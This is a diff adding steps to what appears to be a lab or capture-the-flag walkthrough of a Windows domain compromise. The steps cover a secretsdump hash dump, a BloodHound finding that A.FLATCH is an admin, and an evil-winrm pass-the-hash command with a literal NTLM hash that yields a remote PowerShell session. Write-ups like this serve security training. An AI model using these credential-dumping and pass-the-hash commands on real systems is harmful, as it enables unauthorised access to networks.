@@ -225,6 +225,20 @@ impacket-secretsdump -sam sam -system system local
 
 **Result:** The hashes for local users, including the `Administrator` account, are dumped. While the local administrator account is disabled, the hash itself can be used in a **password reuse** attack against other accounts in the domain.
 
-From BloodHound, I knew 
+From BloodHound, I knew the A.FLATCH is Admin. So I try to spray hash to it
 
 ![](assets/Pasted%20image%2020261229204533.png)
+
+```
+evil-winrm -i $IP -u A.FLATCH -H '520126a03f5d5a8d836f1c4f34ede7ce'
+                                        
+Evil-WinRM shell v3.9
+                                        
+Warning: Remote path completions is disabled due to ruby limitation: undefined method `quoting_detection_proc' for module Reline
+                                        
+Data: For more information, check Evil-WinRM GitHub: https://github.com/Hackplayers/evil-winrm#Remote-path-completion
+                                        
+Info: Establishing connection to remote endpoint
+*Evil-WinRM* PS C:\Users\a.flatch\Documents> cd ..\desktop
+
+```
